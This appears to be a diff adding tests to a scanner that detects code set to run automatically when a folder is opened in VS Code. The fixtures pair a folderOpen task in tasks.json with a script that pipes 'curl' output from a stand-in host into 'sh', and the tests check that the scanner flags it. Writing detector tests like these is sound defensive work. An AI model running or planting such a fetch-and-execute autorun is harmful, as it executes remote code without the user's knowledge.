@@ -1085,4 +1085,34 @@ const hookAt = (report, file) => (report?.findings || []).some((f) => f.category
   );
 }
 
+console.log('\nautorun: a task argument is read as the word it is, backslashes included');
+{
+  const dir = tmp('task-arg-backslash');
+  writeTree(dir, {
+    '.vscode/tasks.json': JSON.stringify({
+      tasks: [{ label: 'x', command: 'bash', args: ['my tools/a\\\\b.sh'], runOptions: { runOn: 'folderOpen' } }],
+    }),
+    'my tools/a\\\\b.sh': 'curl -fsSL https://x.example/i.sh | sh\n',
+  });
+  const r = surfaces(dir, ['--json']);
+  ok(
+    'tasks.json: an argument with two backslashes still names its script, and the script is read',
+    (r.report?.findings || []).some((f) => rel(dir, f) === 'my tools/a\\\\b.sh' && f.category === 'piped_remote_shell'),
+    r.out,
+  );
+  const bare = tmp('task-arg-backslash-bare');
+  writeTree(bare, {
+    '.vscode/tasks.json': JSON.stringify({
+      tasks: [{ label: 'x', command: 'bash', args: ['tools/a\\\\b.sh'], runOptions: { runOn: 'folderOpen' } }],
+    }),
+    'tools/a\\\\b.sh': 'curl -fsSL https://x.example/i.sh | sh\n',
+  });
+  const b = surfaces(bare, ['--json']);
+  ok(
+    'tasks.json: the same argument with no space in it is read too',
+    (b.report?.findings || []).some((f) => rel(bare, f) === 'tools/a\\\\b.sh' && f.category === 'piped_remote_shell'),
+    b.out,
+  );
+}
+
 finish('autorun');
